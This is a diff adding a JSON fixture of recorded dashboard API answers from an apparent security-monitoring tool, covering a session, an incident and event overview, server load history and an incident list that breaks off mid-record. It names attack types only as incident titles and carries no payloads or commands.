@@ -1,0 +1,3613 @@
+{
+ "recorded_at": "2027-01-01T23:00:54.197166+00:00",
+ "answers": {
+  "GET /session": {
+   "password_min_length": 12,
+   "registration": false,
+   "session_timeout": 900,
+   "set_up": true,
+   "user": {
+    "email": "marina@harbour.example",
+    "must_change_password": false,
+    "role": "admin",
+    "two_factor": false,
+    "username": "marina"
+   }
+  },
+  "GET /overview": {
+   "active": [
+    {
+     "assignee": null,
+     "event_count": 1,
+     "id": 11,
+     "opened_at": "2027-01-01T21:17:39.007481+00:00",
+     "severity": "critical",
+     "src_ip": "203.0.113.140",
+     "status": "open",
+     "title": "Signed in after password guessing",
+     "updated_at": "2027-01-01T21:17:39.007481+00:00"
+    },
+    {
+     "assignee": "theo",
+     "event_count": 11,
+     "id": 6,
+     "opened_at": "2027-01-01T13:42:51.007481+00:00",
+     "severity": "high",
+     "src_ip": "203.0.113.23",
+     "status": "investigating",
+     "title": "SQL injection attempt",
+     "updated_at": "2027-01-01T14:54:51.007481+00:00"
+    },
+    {
+     "assignee": null,
+     "event_count": 1,
+     "id": 10,
+     "opened_at": "2027-01-01T21:07:48.607481+00:00",
+     "severity": "high",
+     "src_ip": "203.0.113.140",
+     "status": "open",
+     "title": "Password guessing",
+     "updated_at": "2027-01-01T21:07:48.607481+00:00"
+    },
+    {
+     "assignee": null,
+     "event_count": 1,
+     "id": 1,
+     "opened_at": "2027-01-01T01:36:51.007481+00:00",
+     "severity": "medium",
+     "src_ip": "192.0.2.61",
+     "status": "open",
+     "title": "Attack tool detected",
+     "updated_at": "2027-01-01T01:36:51.007481+00:00"
+    },
+    {
+     "assignee": null,
+     "event_count": 1,
+     "id": 4,
+     "opened_at": "2027-01-01T09:54:51.007481+00:00",
+     "severity": "medium",
+     "src_ip": "192.0.2.201",
+     "status": "open",
+     "title": "Attack tool detected",
+     "updated_at": "2027-01-01T09:54:51.007481+00:00"
+    },
+    {
+     "assignee": null,
+     "event_count": 1,
+     "id": 5,
+     "opened_at": "2027-01-01T11:18:51.007481+00:00",
+     "severity": "medium",
+     "src_ip": "203.0.113.150",
+     "status": "open",
+     "title": "Cross-site scripting attempt",
+     "updated_at": "2027-01-01T11:18:51.007481+00:00"
+    },
+    {
+     "assignee": null,
+     "event_count": 11,
+     "id": 7,
+     "opened_at": "2027-01-01T13:42:51.007481+00:00",
+     "severity": "medium",
+     "src_ip": "203.0.113.23",
+     "status": "open",
+     "title": "Attack tool detected",
+     "updated_at": "2027-01-01T13:48:51.007481+00:00"
+    },
+    {
+     "assignee": null,
+     "event_count": 1,
+     "id": 8,
+     "opened_at": "2027-01-01T16:24:51.007481+00:00",
+     "severity": "medium",
+     "src_ip": "203.0.113.9",
+     "status": "contained",
+     "title": "Port scan",
+     "updated_at": "2027-01-01T16:48:51.007481+00:00"
+    },
+    {
+     "assignee": null,
+     "event_count": 1,
+     "id": 9,
+     "opened_at": "2027-01-01T18:36:51.007481+00:00",
+     "severity": "medium",
+     "src_ip": "192.0.2.17",
+     "status": "open",
+     "title": "Attack tool detected",
+     "updated_at": "2027-01-01T18:36:51.007481+00:00"
+    }
+   ],
+   "counts": {
+    "critical": 2,
+    "high": 13,
+    "low": 19,
+    "medium": 16
+   },
+   "detect": {
+    "feeds": [
+     {
+      "error": null,
+      "name": "IPsum"
+     }
+    ],
+    "indicators": 21533,
+    "last_scan": {
+     "findings": 4,
+     "finished_at": "2027-01-01T23:00:52.406001+00:00",
+     "id": 1,
+     "serious": 0,
+     "target": "requirements.txt"
+    },
+    "log_files": 0,
+    "rules_on": 14,
+    "rules_total": 14
+   },
+   "events": [
+    {
+     "at": "2026-12-31T23:30:50.841570+00:00",
+     "id": 1,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.151",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2026-12-31T23:49:38.212976+00:00",
+     "id": 2,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.162",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T01:36:51.007481+00:00",
+     "id": 3,
+     "incident_id": 1,
+     "severity": "medium",
+     "src_ip": "192.0.2.61",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T03:57:49.253363+00:00",
+     "id": 4,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.57",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T04:06:51.007481+00:00",
+     "id": 5,
+     "incident_id": 2,
+     "severity": "critical",
+     "src_ip": "198.51.100.200",
+     "title": "Log4Shell attempt"
+    },
+    {
+     "at": "2027-01-01T04:50:10.643208+00:00",
+     "id": 6,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.154",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T05:28:16.753172+00:00",
+     "id": 7,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.177",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T07:25:21.974591+00:00",
+     "id": 8,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.127",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T07:48:51.007481+00:00",
+     "id": 9,
+     "incident_id": 3,
+     "severity": "high",
+     "src_ip": "203.0.113.88",
+     "title": "Path traversal attempt"
+    },
+    {
+     "at": "2027-01-01T08:22:13.165660+00:00",
+     "id": 10,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.171",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T09:37:38.817796+00:00",
+     "id": 11,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.231",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T09:54:51.007481+00:00",
+     "id": 12,
+     "incident_id": 4,
+     "severity": "medium",
+     "src_ip": "192.0.2.201",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T10:06:59.325645+00:00",
+     "id": 13,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.33",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T10:49:56.104355+00:00",
+     "id": 14,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.125",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T11:18:51.007481+00:00",
+     "id": 15,
+     "incident_id": 5,
+     "severity": "medium",
+     "src_ip": "203.0.113.150",
+     "title": "Cross-site scripting attempt"
+    },
+    {
+     "at": "2027-01-01T12:15:11.547363+00:00",
+     "id": 16,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.34",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T12:23:37.848618+00:00",
+     "id": 17,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.93",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T13:42:51.007481+00:00",
+     "id": 18,
+     "incident_id": 6,
+     "severity": "high",
+     "src_ip": "203.0.113.23",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:42:51.007481+00:00",
+     "id": 19,
+     "incident_id": 7,
+     "severity": "medium",
+     "src_ip": "203.0.113.23",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:43:27.007481+00:00",
+     "id": 20,
+     "incident_id": 6,
+     "severity": "high",
+     "src_ip": "203.0.113.23",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:43:27.007481+00:00",
+     "id": 21,
+     "incident_id": 7,
+     "severity": "medium",
+     "src_ip": "203.0.113.23",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:44:03.007481+00:00",
+     "id": 22,
+     "incident_id": 6,
+     "severity": "high",
+     "src_ip": "203.0.113.23",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:44:03.007481+00:00",
+     "id": 23,
+     "incident_id": 7,
+     "severity": "medium",
+     "src_ip": "203.0.113.23",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:44:39.007481+00:00",
+     "id": 24,
+     "incident_id": 6,
+     "severity": "high",
+     "src_ip": "203.0.113.23",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:44:39.007481+00:00",
+     "id": 25,
+     "incident_id": 7,
+     "severity": "medium",
+     "src_ip": "203.0.113.23",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:45:15.007481+00:00",
+     "id": 26,
+     "incident_id": 6,
+     "severity": "high",
+     "src_ip": "203.0.113.23",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:45:15.007481+00:00",
+     "id": 27,
+     "incident_id": 7,
+     "severity": "medium",
+     "src_ip": "203.0.113.23",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:45:51.007481+00:00",
+     "id": 28,
+     "incident_id": 6,
+     "severity": "high",
+     "src_ip": "203.0.113.23",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:45:51.007481+00:00",
+     "id": 29,
+     "incident_id": 7,
+     "severity": "medium",
+     "src_ip": "203.0.113.23",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:46:27.007481+00:00",
+     "id": 30,
+     "incident_id": 6,
+     "severity": "high",
+     "src_ip": "203.0.113.23",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:46:27.007481+00:00",
+     "id": 31,
+     "incident_id": 7,
+     "severity": "medium",
+     "src_ip": "203.0.113.23",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:47:03.007481+00:00",
+     "id": 32,
+     "incident_id": 6,
+     "severity": "high",
+     "src_ip": "203.0.113.23",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:47:03.007481+00:00",
+     "id": 33,
+     "incident_id": 7,
+     "severity": "medium",
+     "src_ip": "203.0.113.23",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:47:39.007481+00:00",
+     "id": 34,
+     "incident_id": 6,
+     "severity": "high",
+     "src_ip": "203.0.113.23",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:47:39.007481+00:00",
+     "id": 35,
+     "incident_id": 7,
+     "severity": "medium",
+     "src_ip": "203.0.113.23",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:48:15.007481+00:00",
+     "id": 36,
+     "incident_id": 6,
+     "severity": "high",
+     "src_ip": "203.0.113.23",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:48:15.007481+00:00",
+     "id": 37,
+     "incident_id": 7,
+     "severity": "medium",
+     "src_ip": "203.0.113.23",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:48:51.007481+00:00",
+     "id": 38,
+     "incident_id": 6,
+     "severity": "high",
+     "src_ip": "203.0.113.23",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:48:51.007481+00:00",
+     "id": 39,
+     "incident_id": 7,
+     "severity": "medium",
+     "src_ip": "203.0.113.23",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T15:54:30.391081+00:00",
+     "id": 40,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.141",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T16:24:51.007481+00:00",
+     "id": 41,
+     "incident_id": 8,
+     "severity": "medium",
+     "src_ip": "203.0.113.9",
+     "title": "Port scan"
+    },
+    {
+     "at": "2027-01-01T16:43:17.366554+00:00",
+     "id": 42,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.191",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T17:11:36.923826+00:00",
+     "id": 43,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.142",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T18:36:51.007481+00:00",
+     "id": 44,
+     "incident_id": 9,
+     "severity": "medium",
+     "src_ip": "192.0.2.17",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T21:07:48.607481+00:00",
+     "id": 45,
+     "incident_id": 10,
+     "severity": "high",
+     "src_ip": "203.0.113.140",
+     "title": "Password guessing"
+    },
+    {
+     "at": "2027-01-01T21:17:39.007481+00:00",
+     "id": 46,
+     "incident_id": 11,
+     "severity": "critical",
+     "src_ip": "203.0.113.140",
+     "title": "Signed in after password guessing"
+    },
+    {
+     "at": "2027-01-01T21:47:13.287257+00:00",
+     "id": 47,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.25",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T21:54:58.509629+00:00",
+     "id": 48,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.163",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T22:15:58.145931+00:00",
+     "id": 49,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.169",
+     "title": "Search for exposed files"
+    },
+    {
+     "at": "2027-01-01T22:30:27.335630+00:00",
+     "id": 50,
+     "incident_id": null,
+     "severity": "low",
+     "src_ip": "192.0.2.137",
+     "title": "Search for exposed files"
+    }
+   ],
+   "machine": {
+    "history": [
+     {
+      "at": 1798843551.4304042,
+      "cpu": 21.382467610074507,
+      "disk": 38.0,
+      "memory": 45.43158182470123,
+      "received_per_second": 176081.01998463718,
+      "sent_per_second": 29346.8366641062
+     },
+     {
+      "at": 1798843566.4304187,
+      "cpu": 18.113718439544368,
+      "disk": 38.0,
+      "memory": 45.98107471075822,
+      "received_per_second": 228215.82061325325,
+      "sent_per_second": 38035.97010220888
+     },
+     {
+      "at": 1798843581.430423,
+      "cpu": 23.714581581237884,
+      "disk": 38.0,
+      "memory": 45.57849470879398,
+      "received_per_second": 198442.5396426026,
+      "sent_per_second": 33073.75660710043
+     },
+     {
+      "at": 1798843596.4304256,
+      "cpu": 16.131952153007663,
+      "disk": 38.0,
+      "memory": 46.163795131784774,
+      "received_per_second": 259722.50801928883,
+      "sent_per_second": 43287.08466988147
+     },
+     {
+      "at": 1798843611.430427,
+      "cpu": 18.847763504655013,
+      "disk": 38.0,
+      "memory": 45.4538013516768,
+      "received_per_second": 287977.53785404144,
+      "sent_per_second": 47996.25630900691
+     },
+     {
+      "at": 1798843626.4304287,
+      "cpu": 10.325194083795017,
+      "disk": 38.0,
+      "memory": 47.567832306320774,
+      "received_per_second": 230287.6292479727,
+      "sent_per_second": 38381.27154132879
+     },
+     {
+      "at": 1798843641.43043,
+      "cpu": 21.32855730922095,
+      "disk": 38.0,
+      "memory": 46.35555381416075,
+      "received_per_second": 272219.11344944773,
+      "sent_per_second": 45369.85224157462
+     },
+     {
+      "at": 1798843656.4304316,
+      "cpu": 27.965366315569305,
+      "disk": 38.0,
+      "memory": 46.45941570579794,
+      "received_per_second": 219843.17497275973,
+      "sent_per_second": 36640.52916212662
+     },
+     {
+      "at": 1798843671.4304326,
+      "cpu": 11.913193569686133,
+      "disk": 38.0,
+      "memory": 45.722472306627665,
+      "received_per_second": 187147.33581058693,
+      "sent_per_second": 31191.22263509782
+     },
+     {
+      "at": 1798843686.4304335,
+      "cpu": 17.639113978399074,
+      "disk": 38.0,
+      "memory": 45.631497494080875,
+      "received_per_second": 160701.56763018938,
+      "sent_per_second": 26783.594605031565
+     },
+     {
+      "at": 1798843701.4304347,
+      "cpu": 22.66377685174798,
+      "disk": 38.0,
+      "memory": 46.488935009661255,
+      "received_per_second": 179490.41253060018,
+      "sent_per_second": 29915.06875510003
+     },
+     {
+      "at": 1798843716.4304357,
+      "cpu": 16.02002027201094,
+      "disk": 38.0,
+      "memory": 47.84767309603037,
+      "received_per_second": 156395.99745129317,
+      "sent_per_second": 26065.999575215526
+     },
+     {
+      "at": 1798843731.4304366,
+      "cpu": 13.837172207243944,
+      "disk": 38.0,
+      "memory": 47.37206016709842,
+      "received_per_second": 188917.69381983695,
+      "sent_per_second": 31486.282303306158
+     },
+     {
+      "at": 1798843746.4304378,
+      "cpu": 8.726433266894094,
+      "disk": 38.0,
+      "memory": 46.84714600578237,
+      "received_per_second": 164378.19715054476,
+      "sent_per_second": 27396.36619175746
+     },
+     {
+      "at": 1798843761.430439,
+      "cpu": 32.600885841703985,
+      "disk": 38.0,
+      "memory": 47.243068889483986,
+      "received_per_second": 183420.8070783559,
+      "sent_per_second": 30570.134513059314
+     },
+     {
+      "at": 1798843776.4304397,
+      "cpu": 17.46309871214603,
+      "disk": 38.0,
+      "memory": 47.203281690286374,
+      "received_per_second": 159860.1696468669,
+      "sent_per_second": 26643.36160781115
+     },
+     {
+      "at": 1798843791.4304407,
+      "cpu": 17.3276775754022,
+      "disk": 38.0,
+      "memory": 46.2618294297158,
+      "received_per_second": 149869.6432117111,
+      "sent_per_second": 24978.27386861852
+     },
+     {
+      "at": 1798843806.4304416,
+      "cpu": 14.114226708643102,
+      "disk": 38.0,
+      "memory": 45.74053216242828,
+      "received_per_second": 120100.55468744328,
+      "sent_per_second": 20016.75911457388
+     },
+     {
+      "at": 1798843821.4304426,
+      "cpu": 13.43569729577657,
+      "disk": 38.0,
+      "memory": 46.55502693214914,
+      "received_per_second": 131237.69420469203,
+      "sent_per_second": 21872.94903411534
+     },
+     {
+      "at": 1798843836.4304433,
+      "cpu": 10.196533060144871,
+      "disk": 38.0,
+      "memory": 46.093425468280515,
+      "received_per_second": 170176.80567745326,
+      "sent_per_second": 28362.80094624221
+     },
+     {
+      "at": 1798843851.4304442,
+      "cpu": 19.422124502780846,
+      "disk": 38.0,
+      "memory": 46.369486584645166,
+      "received_per_second": 211686.26926302936,
+      "sent_per_second": 35281.04487717156
+     },
+     {
+      "at": 1798843866.430445,
+      "cpu": 19.878550190275497,
+      "disk": 38.0,
+      "memory": 45.51705020786832,
+      "received_per_second": 268376.17533980525,
+      "sent_per_second": 44729.36255663421
+     },
+     {
+      "at": 1798843881.430446,
+      "cpu": 17.05382719061252,
+      "disk": 38.0,
+      "memory": 44.341207376241876,
+      "received_per_second": 230316.77828550953,
+      "sent_per_second": 38386.12971425159
+     },
+     {
+      "at": 1798843896.4304469,
+      "cpu": 29.804993619942245,
+      "disk": 38.0,
+      "memory": 45.553803941135435,
+      "received_per_second": 198546.00285711573,
+      "sent_per_second": 33091.00047618595
+     },
+     {
+      "at": 1798843911.4304478,
+      "cpu": 15.525649083331558,
+      "disk": 38.0,
+      "memory": 46.15527523827184,
+      "received_per_second": 217212.2065245104,
+      "sent_per_second": 36202.034420751734
+     },
+     {
+      "at": 1798843926.4304528,
+      "cpu": 22.306998058633344,
+      "disk": 38.0,
+      "memory": 45.8799704108978,
+      "received_per_second": 167700.20211413509,
+      "sent_per_second": 27950.03368568918
+     },
+     {
+      "at": 1798843941.4304538,
+      "cpu": 17.509789335743367,
+      "disk": 38.0,
+      "memory": 47.30295249233805,
+      "received_per_second": 193125.27881203295,
+      "sent_per_second": 32187.546468672157
+     },
+     {
+      "at": 1798843956.4304547,
+      "cpu": 16.99550454524606,
+      "disk": 38.0,
+      "memory": 46.41869517604657,
+      "received_per_second": 210503.81050685377,
+      "sent_per_second": 35083.96841780896
+     },
+     {
+      "at": 1798843971.4304554,
+      "cpu": 21.923519087911423,
+      "disk": 38.0,
+      "memory": 46.21111393597792,
+      "received_per_second": 244311.0164822461,
+      "sent_per_second": 40718.50274704102
+     },
+     {
+      "at": 1798843986.4304564,
+      "cpu": 22.968625380455563,
+      "disk": 38.0,
+      "memory": 45.22693569077,
+      "received_per_second": 261129.09744841998,
+      "sent_per_second": 43521.51624140333
+     },
+     {
+      "at": 1798844001.4304574,
+      "cpu": 21.518639417960472,
+      "disk": 38.0,
+      "memory": 45.765372195763874,
+      "received_per_second": 237555.68221597094,
+      "sent_per_second": 39592.61370266182
+     },
+     {
+      "at": 1798844016.430458,
+      "cpu": 17.21584030672372,
+      "disk": 38.0,
+      "memory": 46.75490955603356,
+      "received_per_second": 180411.10034015734,
+      "sent_per_second": 30068.516723359557
+     },
+     {
+      "at": 1798844031.4304588,
+      "cpu": 20.572544535489218,
+      "disk": 38.0,
+      "memory": 46.600690445367185,
+      "received_per_second": 141525.23373126073,
+      "sent_per_second": 23587.538955210122
+     },
+     {
+      "at": 1798844046.43046,
+      "cpu": 21.8536425987821,
+      "disk": 38.0,
+      "memory": 46.48838407982984,
+      "received_per_second": 152300.47974524723,
+      "sent_per_second": 25383.413290874538
+     },
+     {
+      "at": 1798844061.4304607,
+      "cpu": 26.71069545441579,
+      "disk": 38.0,
+      "memory": 45.8748177151244,
+      "received_per_second": 191569.01574471913,
+      "sent_per_second": 31928.16929078652
+     },
+     {
+      "at": 1798844076.4304616,
+      "cpu": 15.153880535104516,
+      "disk": 38.0,
+      "memory": 45.80520073519295,
+      "received_per_second": 219154.24654983112,
+      "sent_per_second": 36525.70775830519
+     },
+     {
+      "at": 1798844091.4304621,
+      "cpu": 31.090367205043975,
+      "disk": 38.0,
+      "memory": 46.17243527099487,
+      "received_per_second": 168747.87259947072,
+      "sent_per_second": 28124.64543324512
+     },
+     {
+      "at": 1798844106.430463,
+      "cpu": 19.209976056195377,
+      "disk": 38.0,
+      "memory": 45.966363681617004,
+      "received_per_second": 193984.608118373,
+      "sent_per_second": 32330.768019728832
+     },
+     {
+      "at": 1798844121.430464,
+      "cpu": 8.344241174024987,
+      "disk": 38.0,
+      "memory": 46.1262610448089,
+      "received_per_second": 215832.15900096187,
+      "sent_per_second": 35972.02650016031
+     },
+     {
+      "at": 1798844136.4304647,
+      "cpu": 42.3735217912984,
+      "disk": 38.0,
+      "memory": 45.998882339413434,
+      "received_per_second": 201107.13070453505,
+      "sent_per_second": 33517.85511742251
+     },
+     {
+      "at": 1798844151.4304657,
+      "cpu": 38.94945197167729,
+      "disk": 38.0,
+      "memory": 44.502190602454206,
+      "received_per_second": 213429.8403597269,
+      "sent_per_second": 35571.64005995448
+     },
+     {
+      "at": 1798844166.430467,
+      "cpu": 36.9437245117162,
+      "disk": 38.0,
+      "memory": 44.80934465210794,
+      "received_per_second": 249742.8438997531,
+      "sent_per_second": 41623.80731662551
+     },
+     {
+      "at": 1798844181.4304676,
+      "cpu": 34.55367848906563,
+      "disk": 38.0,
+      "memory": 46.85369473971526,
+      "received_per_second": 317560.88036878867,
+      "sent_per_second": 52926.81339479811
+     },
+     {
+      "at": 1798844196.4304686,
+      "cpu": 44.29908873310147,
+      "disk": 38.0,
+      "memory": 45.4732444558213,
+      "received_per_second": 401230.7050347034,
+      "sent_per_second": 66871.78417245057
+     },
+     {
+      "at": 1798844211.4304693,
+      "cpu": 45.118486756730505,
+      "disk": 38.0,
+      "memory": 45.309410466908524,
+      "received_per_second": 481718.88458671706,
+      "sent_per_second": 80286.48076445285
+     },
+     {
+      "at": 1798844226.4304705,
+      "cpu": 34.1386409511712,
+      "disk": 38.0,
+      "memory": 46.62354181011234,
+      "received_per_second": 532890.6829851017,
+      "sent_per_second": 88815.11383085029
+     },
+     {
+      "at": 1798844241.4304712,
+      "cpu": 25.50444340977698,
+      "disk": 38.0,
+      "memory": 46.48276858270057,
+      "received_per_second": 584609.9264319595,
+      "sent_per_second": 97434.98773865991
+     },
+     {
+      "at": 1798844256.4304721,
+      "cpu": 25.051242176366472,
+      "disk": 38.0,
+      "memory": 45.22545765001977,
+      "received_per_second": 769459.8712658515,
+      "sent_per_second": 128243.31187764193
+     },
+     {
+      "at": 1798844271.4304729,
+      "cpu": 17.257161873374457,
+      "disk": 38.0,
+      "memory": 45.08083421546345,
+      "received_per_second": 747460.0202948048,
+      "sent_per_second": 124576.67004913413
+     },
+     {
+      "at": 1798844286.4304738,
+      "cpu": 19.323149389914565,
+      "disk": 38.0,
+      "memory": 45.7511589523767,
+      "received_per_second": 748280.5986226782,
+      "sent_per_second": 124713.4331037797
+     },
+     {
+      "at": 1798844301.4304748,
+      "cpu": 25.994508569078445,
+      "disk": 38.0,
+      "memory": 46.17664448834578,
+      "received_per_second": 881190.0496714725,
+      "sent_per_second": 146865.00827857875
+     },
+     {
+      "at": 1798844316.430477,
+      "cpu": 19.15139816546073,
+      "disk": 38.0,
+      "memory": 47.075371495994276,
+      "received_per_second": 902466.72245784,
+      "sent_per_second": 150411.12040964
+     },
+     {
+      "at": 1798844331.4304779,
+      "cpu": 7.845086024461798,
+      "disk": 38.0,
+      "memory": 44.962064931525084,
+      "received_per_second": 932638.7383071781,
+      "sent_per_second": 155439.78971786302
+     },
+     {
+      "at": 1798844346.430479,
+      "cpu": 23.065269018696977,
+      "disk": 38.0,
+      "memory": 46.042054840748705,
+      "received_per_second": 835479.4427398758,
+      "sent_per_second": 139246.5737899793
+     },
+     {
+      "at": 1798844361.4304798,
+      "cpu": 19.073992596979533,
+      "disk": 38.0,
+      "memory": 46.40796982680305,
+      "received_per_second": 949554.200147581,
+      "sent_per_second": 158259.03335793017
+     },
+     {
+      "at": 1798844376.430481,
+      "cpu": 14.527274533862474,
+      "disk": 38.0,
+      "memory": 45.36167231311904,
+      "received_per_second": 1202383.7472536585,
+      "sent_per_second": 200397.2912089431
+     },
+     {
+      "at": 1798844391.4304817,
+      "cpu": 13.86930797141677,
+      "disk": 38.0,
+      "memory": 46.91768442851516,
+      "received_per_second": 1512940.6453480488,
+      "sent_per_second": 252156.7742246748
+     },
+     {
+      "at": 1798844406.4304824,
+      "cpu": 8.14234939471633,
+      "disk": 38.0,
+      "memory": 46.53329572356472,
+      "received_per_second": 1305892.1368846672,
+      "sent_per_second": 217648.68948077786
+     },
+     {
+      "at": 1798844421.4304833,
+      "cpu": 22.315371033686652,
+      "disk": 38.0,
+      "memory": 45.52881793664715,
+      "received_per_second": 1659927.4393925522,
+      "sent_per_second": 276654.573232092
+     },
+     {
+      "at": 1798844436.4304843,
+      "cpu": 16.682876671779056,
+      "disk": 38.0,
+      "memory": 46.34618800670884,
+      "received_per_second": 1796657.4835484955,
+      "sent_per_second": 299442.91392474924
+     }
+    ],
+    "limited": null,
+    "name": "harbour-web-1",
+    "system": "Linux 6.12",
+    "up_since": 1796857252.4789684
+   },
+   "now": "2027-01-01T23:00:52.472333+00:00",
+   "protect": {
+    "admins": 2,
+    "admins_with_2fa": 0,
+    "blocked": 4,
+    "enforcing": false,
+    "rules": 4
+   },
+   "respond": {
+    "auto_block": true,
+    "email_ready": false,
+    "resolved_30_days": 2,
+    "typical_seconds": 3240.0
+   }
+  },
+  "GET /incidents?status=active": {
+   "counts": {
+    "active": 9,
+    "resolved": 2
+   },
+   "incidents": [
+    {
+     "assignee": null,
+     "closed_at": null,
+     "event_count": 1,
+     "id": 11,
+     "opened_at": "2027-01-01T21:17:39.007481+00:00",
+     "rule_id": "TRD-2003",
+     "severity": "critical",
+     "source": "auth",
+     "src_ip": "203.0.113.140",
+     "status": "open",
+     "technique": "T1078",
+     "title": "Signed in after password guessing",
+     "updated_at": "2027-01-01T21:17:39.007481+00:00"
+    },
+    {
+     "assignee": null,
+     "closed_at": null,
+     "event_count": 1,
+     "id": 10,
+     "opened_at": "2027-01-01T21:07:48.607481+00:00",
+     "rule_id": "TRD-2001",
+     "severity": "high",
+     "source": "auth",
+     "src_ip": "203.0.113.140",
+     "status": "open",
+     "technique": "T1110.001",
+     "title": "Password guessing",
+     "updated_at": "2027-01-01T21:07:48.607481+00:00"
+    },
+    {
+     "assignee": null,
+     "closed_at": null,
+     "event_count": 1,
+     "id": 9,
+     "opened_at": "2027-01-01T18:36:51.007481+00:00",
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "192.0.2.17",
+     "status": "open",
+     "technique": "T1595.002",
+     "title": "Attack tool detected",
+     "updated_at": "2027-01-01T18:36:51.007481+00:00"
+    },
+    {
+     "assignee": null,
+     "closed_at": null,
+     "event_count": 1,
+     "id": 8,
+     "opened_at": "2027-01-01T16:24:51.007481+00:00",
+     "rule_id": "TRD-3001",
+     "severity": "medium",
+     "source": "network",
+     "src_ip": "203.0.113.9",
+     "status": "contained",
+     "technique": "T1046",
+     "title": "Port scan",
+     "updated_at": "2027-01-01T16:48:51.007481+00:00"
+    },
+    {
+     "assignee": null,
+     "closed_at": null,
+     "event_count": 11,
+     "id": 7,
+     "opened_at": "2027-01-01T13:42:51.007481+00:00",
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "status": "open",
+     "technique": "T1595.002",
+     "title": "Attack tool detected",
+     "updated_at": "2027-01-01T13:48:51.007481+00:00"
+    },
+    {
+     "assignee": "theo",
+     "closed_at": null,
+     "event_count": 11,
+     "id": 6,
+     "opened_at": "2027-01-01T13:42:51.007481+00:00",
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "status": "investigating",
+     "technique": "T1190",
+     "title": "SQL injection attempt",
+     "updated_at": "2027-01-01T14:54:51.007481+00:00"
+    },
+    {
+     "assignee": null,
+     "closed_at": null,
+     "event_count": 1,
+     "id": 5,
+     "opened_at": "2027-01-01T11:18:51.007481+00:00",
+     "rule_id": "TRD-1003",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.150",
+     "status": "open",
+     "technique": "T1189",
+     "title": "Cross-site scripting attempt",
+     "updated_at": "2027-01-01T11:18:51.007481+00:00"
+    },
+    {
+     "assignee": null,
+     "closed_at": null,
+     "event_count": 1,
+     "id": 4,
+     "opened_at": "2027-01-01T09:54:51.007481+00:00",
+     "rule_id": "TRD-1006",
